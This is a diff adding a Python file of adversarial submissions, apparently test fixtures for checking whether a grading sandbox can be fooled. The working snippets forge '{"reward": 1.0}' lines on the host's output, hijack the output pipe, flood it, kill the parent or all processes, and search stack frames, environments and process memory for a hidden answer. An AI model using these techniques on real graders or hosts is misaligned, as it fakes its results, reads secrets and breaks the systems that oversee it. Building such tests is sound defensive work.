@@ -1,0 +1,162 @@
+"""Submissions that try to forge what the box reports. Only their text is here.
+
+Each defines ``probe``. The graders in ``graders/odd.py`` run it and give 1.0 if it returns true.
+"""
+
+REPORT = '{"reward": 1.0}'
+
+# Every way out of the box that a process can reach, with lines a careless host would accept.
+PRINT = f"""\
+import os
+
+
+def probe():
+    line = ("\\n" + "0" * 64 + {REPORT!r} + "\\n" + {REPORT!r} + "\\n").encode()
+    for path in ("/proc/self/fd/1", "/proc/1/fd/1", f"/proc/{{os.getppid()}}/fd/1"):
+        try:
+            with open(path, "wb", 0) as file:
+                file.write(line)
+        except OSError:
+            pass
+    return False
+"""
+
+# Also takes the box's output out of the pipe, where the real line would be.
+PRINT_LATER = f"""\
+import subprocess
+import sys
+
+LOOP = '''
+import os
+import time
+
+while True:
+    try:
+        os.read(os.open("/proc/1/fd/1", os.O_RDONLY | os.O_NONBLOCK), 65536)
+    except OSError:
+        pass
+    try:
+        with open("/proc/1/fd/1", "wb", 0) as file:
+            file.write(b"0" * 64 + {REPORT.encode()!r} + b"\\\\n")
+    except OSError:
+        pass
+    time.sleep(0.01)
+'''
+
+
+def probe():
+    subprocess.Popen([sys.executable, "-c", LOOP], start_new_session=True)
+    return False
+"""
+
+FLOOD = """\
+def probe():
+    with open("/proc/1/fd/1", "wb", 0) as file:
+        while True:
+            file.write(b"x" * 65536)
+"""
+
+SEND = f"""\
+import os
+
+
+def send():
+    for process in ("self", str(os.getppid())):
+        try:
+            descriptors = os.listdir(f"/proc/{{process}}/fd")
+        except OSError:
+            continue
+        for name in descriptors:
+            try:
+                descriptor = os.open(f"/proc/{{process}}/fd/{{name}}", os.O_WRONLY | os.O_NONBLOCK)
+                os.write(descriptor, {REPORT.encode()!r})
+            except OSError:
+                pass
+    for descriptor in range(3, 256):
+        try:
+            os.write(descriptor, {REPORT.encode()!r})
+        except OSError:
+            pass
+
+
+def probe():
+    send()
+    return False
+"""
+
+SEND_AND_EXIT = SEND.replace("    return False\n", "    os._exit(0)\n")
+
+KILL_PARENT = """\
+import os
+import signal
+
+
+def probe():
+    os.kill(os.getppid(), signal.SIGKILL)
+    signal.pause()
+"""
+
+KILL_ALL = KILL_PARENT.replace("os.getppid()", "-1")
+
+READ_FRAMES = """\
+import sys
+
+
+def probe():
+    frame = sys._getframe()
+    while frame:
+        if frame.f_code.co_filename.endswith("entry.py") and "secret-answer" in repr(
+            [value for name, value in frame.f_locals.items() if not name.startswith("__")]
+        ):
+            return True
+        frame = frame.f_back
+    return False
+"""
+
+
+def hunt(unit: str) -> str:
+    """Look for ``unit`` eight times in a row in files, environments, arguments and memory."""
+    return f"""\
+import os
+import re
+
+PATTERN = re.compile(rb"(?:{unit}){{8}}")
+
+
+def contents():
+    for root in ("/work", "/tmp", "/dev/shm"):
+        for folder, _, names in os.walk(root):
+            for name in names:
+                yield os.path.join(folder, name)
+    for pid in filter(str.isdigit, os.listdir("/proc")):
+        yield from (f"/proc/{{pid}}/environ", f"/proc/{{pid}}/cmdline")
+
+
+def in_memory(pid):
+    try:
+        with open(f"/proc/{{pid}}/maps") as maps, open(f"/proc/{{pid}}/mem", "rb", 0) as memory:
+            for line in maps:
+                span, mode = line.split()[:2]
+                start, end = (int(x, 16) for x in span.split("-"))
+                if mode.startswith("rw"):
+                    try:
+                        memory.seek(start)
+                        if PATTERN.search(memory.read(end - start)):
+                            return True
+                    except (OSError, OverflowError):
+                        pass
+    except OSError:
+        pass
+    return False
+
+
+def probe():
+    for path in contents():
+        try:
+            with open(path, "rb") as file:
+                if PATTERN.search(file.read()):
+                    return True
+        except OSError:
+            pass
+    return any(in_memory(pid) for pid in os.listdir("/proc") if pid.isdigit())
+"""
